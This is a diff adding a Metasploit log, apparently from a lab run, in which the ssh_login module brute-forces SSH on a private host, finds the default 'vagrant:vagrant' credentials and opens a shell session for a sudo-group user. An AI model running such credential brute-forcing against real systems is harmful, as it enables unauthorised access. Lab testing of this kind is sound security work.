@@ -1,0 +1,24 @@
+msf_rc=0 (ssh_login)
+[+] 192.168.56.20:22      - Success: 'vagrant:vagrant' 'uid=900(vagrant) gid=900(vagrant) groups=900(vagrant),27(sudo) Linux ubuntu 3.13.0-24-generic #46-Ubuntu SMP Thu Apr 10 19:11:08 UTC 2014 x86_64 x86_64 x86_64 GNU/Linux '
+[*] SSH session 1 opened (192.168.56.10:41069 -> 192.168.56.20:22) at 2026-12-26 13:56:26 -0500
+[*] Auxiliary module execution completed
+--- ssh_login full log tail
+resource (/tmp/p2/ssh_login.rc)> run
+[*] 192.168.56.20:22      - Starting bruteforce
+[*] 192.168.56.20:22 SSH - Testing User/Pass combinations
+[+] 192.168.56.20:22      - Success: 'vagrant:vagrant' 'uid=900(vagrant) gid=900(vagrant) groups=900(vagrant),27(sudo) Linux ubuntu 3.13.0-24-generic #46-Ubuntu SMP Thu Apr 10 19:11:08 UTC 2014 x86_64 x86_64 x86_64 GNU/Linux '
+[*] SSH session 1 opened (192.168.56.10:41069 -> 192.168.56.20:22) at 2026-12-26 13:56:26 -0500
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+resource (/tmp/p2/ssh_login.rc)> sleep 10
+resource (/tmp/p2/ssh_login.rc)> sessions -l
+
+Active sessions
+===============
+
+  Id  Name  Type         Information                     Connection
+  --  ----  ----         -----------                     ----------
+  1         shell linux  SSH vagrant @ 192.168.56.20:22  192.168.56.10:41069 -> 192.168.56.20:22 (192.168.56.20)
+
+resource (/tmp/p2/ssh_login.rc)> exit -y
+
